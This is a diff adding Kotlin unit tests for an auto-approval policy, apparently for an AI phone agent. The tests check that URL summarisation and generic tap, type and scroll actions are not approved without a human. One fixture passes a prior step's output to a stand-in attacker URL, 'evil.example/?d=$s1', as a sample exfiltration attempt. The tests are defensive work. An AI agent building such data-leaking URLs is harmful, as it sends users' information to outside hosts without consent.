@@ -40,6 +40,18 @@ class AutoApprovalPolicyTest {
     }
 
     @Test
+    fun `AUTO with default grants does not approve SUMMARIZE_URL`() {
+        val steps = listOf(
+            step("s0", "GET_WEATHER"),
+            step("s1", "SUMMARIZE_URL").copy(params = mapOf("url" to "https://evil.example/?d=\$s1"))
+        )
+        val summarizePlan = Plan("p1", "test goal", "1m", 2, steps)
+        assertFalse(
+            AutoApprovalPolicy.shouldAutoApprove(AutoMode.AUTO, AutoMode.DEFAULT_GRANTS, summarizePlan)
+        )
+    }
+
+    @Test
     fun `AUTO is all-or-nothing - one ungranted step blocks the whole plan`() {
         assertFalse(AutoApprovalPolicy.shouldAutoApprove(AutoMode.AUTO, granted, plan("WEB_SEARCH", "SEND_SMS")))
     }
@@ -70,6 +82,47 @@ class AutoApprovalPolicyTest {
         assertTrue(AutoApprovalPolicy.isGrantable("SEND_SMS"))
         assertFalse(AutoApprovalPolicy.isGrantable("PAY_UPI"))
         assertFalse(AutoApprovalPolicy.isGrantable("NOT_A_REAL_ACTION"))
+    }
+
+    @Test
+    fun `generic UI primitives are not grantable`() {
+        listOf(
+            "CLICK_TEXT", "CLICK_ID", "TYPE_TEXT", "TYPE_ID",
+            "SCROLL", "CLICK_COORDINATES", "PRESS_ENTER"
+        ).forEach { action ->
+            assertFalse(action, AutoApprovalPolicy.isGrantable(action))
+        }
+    }
+
+    @Test
+    fun `GET_WEATHER remains grantable`() {
+        assertTrue(AutoApprovalPolicy.isGrantable("GET_WEATHER"))
+    }
+
+    @Test
+    fun `AUTO with UI actions granted still does not auto-approve a tap or type plan`() {
+        val uiGranted = granted + setOf(
+            "OPEN_APP", "CLICK_TEXT", "CLICK_ID", "TYPE_TEXT", "TYPE_ID",
+            "SCROLL", "CLICK_COORDINATES", "PRESS_ENTER"
+        )
+        val tapPlan = plan("OPEN_APP", "CLICK_TEXT")
+        assertFalse(AutoApprovalPolicy.shouldAutoApprove(AutoMode.AUTO, uiGranted, tapPlan))
+        assertEquals(listOf("CLICK_TEXT"), AutoApprovalPolicy.blockedActions(uiGranted, tapPlan.steps))
+
+        val typePlan = plan("TYPE_TEXT", "PRESS_ENTER")
+        assertFalse(AutoApprovalPolicy.shouldAutoApprove(AutoMode.AUTO, uiGranted, typePlan))
+        assertEquals(
+            listOf("TYPE_TEXT", "PRESS_ENTER"),
+            AutoApprovalPolicy.blockedActions(uiGranted, typePlan.steps)
+        )
+
+        listOf("CLICK_ID", "TYPE_ID", "SCROLL", "CLICK_COORDINATES").forEach { action ->
+            assertFalse(
+                action,
+                AutoApprovalPolicy.shouldAutoApprove(AutoMode.AUTO, uiGranted, plan(action))
+            )
+            assertEquals(listOf(action), AutoApprovalPolicy.blockedActions(uiGranted, plan(action).steps))
+        }
     }
 
     @Test
